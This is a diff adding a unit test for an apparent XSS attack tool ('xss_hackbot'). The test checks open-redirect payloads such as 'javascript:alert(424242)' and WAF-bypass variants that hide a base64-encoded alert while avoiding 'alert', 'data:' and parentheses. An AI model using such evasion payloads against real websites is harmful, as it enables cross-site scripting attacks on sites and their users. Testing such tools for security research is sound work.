@@ -49,6 +49,31 @@ class PayloadTests(unittest.TestCase):
         out2 = personalize("<svg onload=alert`1`>", 99)
         self.assertIn("alert(99)", out2)
 
+    def test_redirect_payloads(self):
+        import base64
+        import re
+
+        from xss_hackbot.payloads import (
+            REDIRECT_PARAMS, redirect_payloads, redirect_waf_bypass_payloads,
+        )
+        self.assertIn("next_url", REDIRECT_PARAMS)
+        ps = redirect_payloads(424242)
+        self.assertIn("lol:javascript:alert(424242)", ps)
+        self.assertIn("javascript:alert(424242)", ps)
+
+        ev = redirect_waf_bypass_payloads(424242)
+        self.assertTrue(ev)
+        for p in ev:
+            self.assertNotIn("alert", p)
+            self.assertNotIn("data:", p)
+            self.assertNotIn("(", p)
+            self.assertNotIn(")", p)
+            self.assertIn("\\x3c", p)
+            self.assertIn("'dat'", p)
+            m = re.search(r"base64,([A-Za-z0-9+/=]+)", p)
+            self.assertIsNotNone(m, p)
+            self.assertEqual(base64.b64decode(m.group(1)).decode(), "alert(424242)")
+
 
 if __name__ == "__main__":
     unittest.main()
